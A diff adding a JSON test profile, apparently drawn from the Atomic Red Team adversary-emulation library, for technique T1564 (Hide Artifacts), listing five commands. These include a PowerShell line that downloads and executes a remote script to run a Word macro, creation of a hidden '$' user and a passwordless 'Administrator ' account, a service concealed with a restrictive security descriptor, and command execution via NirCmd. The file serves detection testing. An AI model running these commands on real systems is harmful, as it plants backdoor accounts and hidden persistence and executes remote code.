@@ -1,0 +1,59 @@
+{
+  "profile_id": "profile_t1564",
+  "name": "T1564: Hide Artifacts",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1564.",
+  "technique_ids": [
+    "T1564"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1564",
+      "technique_name": "Hide Artifacts",
+      "name": "Extract binary files via VBA",
+      "auto_generated_guid": "6afe288a-8a8b-4d33-a629-8d03ba9dad3a",
+      "executor": "powershell",
+      "command": "$macro = [System.IO.File]::ReadAllText(\"PathToAtomicsFolder\\T1564\\src\\T1564-macrocode.txt\")\n$macro = $macro -replace \"aREPLACEMEa\", \"PathToAtomicsFolder\\T1564\\bin\\extractme.bin\"\n[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing)\nInvoke-Maldoc -macroCode \"$macro\" -officeProduct \"Word\" -sub \"Extract\" -NoWrap\n"
+    },
+    {
+      "technique_id": "T1564",
+      "technique_name": "Hide Artifacts",
+      "name": "Create a Hidden User Called \"$\"",
+      "auto_generated_guid": "2ec63cc2-4975-41a6-bf09-dffdfb610778",
+      "executor": "command_prompt",
+      "command": "net user $ ATOMIC123! /add /active:yes"
+    },
+    {
+      "technique_id": "T1564",
+      "technique_name": "Hide Artifacts",
+      "name": "Create an \"Administrator \" user (with a space on the end)",
+      "auto_generated_guid": "5bb20389-39a5-4e99-9264-aeb92a55a85c",
+      "executor": "powershell",
+      "command": "New-LocalUser -Name \"Administrator \" -NoPassword"
+    },
+    {
+      "technique_id": "T1564",
+      "technique_name": "Hide Artifacts",
+      "name": "Create and Hide a Service with sc.exe",
+      "auto_generated_guid": "333c7de0-6fbe-42aa-ac2b-c7e40b18246a",
+      "executor": "command_prompt",
+      "command": "sc.exe create #{service_name} binPath= \"#{executable_command}\"\nsc sdset #{service_name} \"D:(D;;DCLCWPDTSD;;;IU)(D;;DCLCWPDTSD;;;SU)(D;;DCLCWPDTSD;;;BA)(A;;CCLCSWLOCRRC;;;IU)(A;;CCLCSWLOCRRC;;;SU)(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)S:(AU;FA;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;WD)\"\n"
+    },
+    {
+      "technique_id": "T1564",
+      "technique_name": "Hide Artifacts",
+      "name": "Command Execution with NirCmd",
+      "auto_generated_guid": "2748ab4a-1e0b-4cf2-a2b0-8ef765bec7be",
+      "executor": "powershell",
+      "command": "cmd /c \"#{nircmd_location}\" #{command_to_execute}\n"
+    }
+  ]
+}
